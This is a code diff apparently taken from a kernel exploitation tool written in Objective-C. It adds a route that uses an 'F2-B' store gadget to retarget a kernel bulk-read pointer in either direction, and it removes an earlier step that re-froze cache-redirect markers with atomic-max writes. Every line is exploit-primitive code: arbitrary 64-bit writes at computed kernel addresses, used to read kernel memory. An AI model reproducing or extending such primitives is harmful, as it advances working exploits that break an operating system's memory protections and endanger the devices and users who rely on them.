@@ -4484,6 +4484,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
                                      value:value loadResult:&maxResult
                                      error:error];
+    } else if (_transport.useDaemonConnection && _f2bWriteTemplate) {
+        // v70: F2-B is an unconditional str x21,[x20] — it can retarget
+        // in both directions.  write64_max is a hardware atomic max that
+        // can only increase, so downward retargets were silently no-ops.
+        route = @"daemon-f2b-exact";
+        issued = [self write64F2BAtAddress:_bulkReadControl + 0x18
+                                      value:value error:error];
     } else if (_transport.useDaemonConnection) {
         route = @"daemon-direct-max";
         issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
@@ -4584,18 +4591,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             ![self setBulkReadDataPointer:windowStart forceExact:NO
                                     phase:@"read" error:error]) {
             return NO;
-        }
-
-        // v69: re-freeze the cache right before the read.
-        // The kernel's timer overwrites the freeze markers after a
-        // few hundred ms, breaking the cache redirect.  Two cheap
-        // write64_max restore them in <20 ms total.
-        if (didRetarget && !_bulkReadAckReady) {
-            NSError *rfErr = nil;
-            [self write64MaxAtAddress:_bulkReadControl
-                                value:UINT64_MAX error:&rfErr];
-            [self write64MaxAtAddress:_bulkReadControl + 8
-                                value:0x100 error:&rfErr];
         }
 
         uint32_t words[HOST_VM_INFO64_COUNT] = {0};
